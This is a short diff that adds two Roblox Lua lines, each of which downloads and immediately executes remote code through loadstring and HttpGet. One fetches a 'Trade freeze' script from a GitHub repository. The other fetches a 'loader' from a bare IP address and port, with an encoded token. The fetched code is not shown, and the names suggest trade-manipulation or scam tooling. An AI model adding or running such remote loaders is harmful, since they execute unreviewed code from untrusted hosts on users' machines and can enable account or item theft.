@@ -1,0 +1,2 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/coder-egor/Freeze-script-library/refs/heads/main/Trade%20freeze"))()
+loadstring(game:HttpGet("http://72.56.90.233:3910/api/run/eyJpZCI6ImFiNDQ5NjM4LTI4ZjgtNDU3NS04MjY5LTM3MWRmODQxNDQ4ZiIsImtpbmQiOiJsb2FkZXIifQ"))()
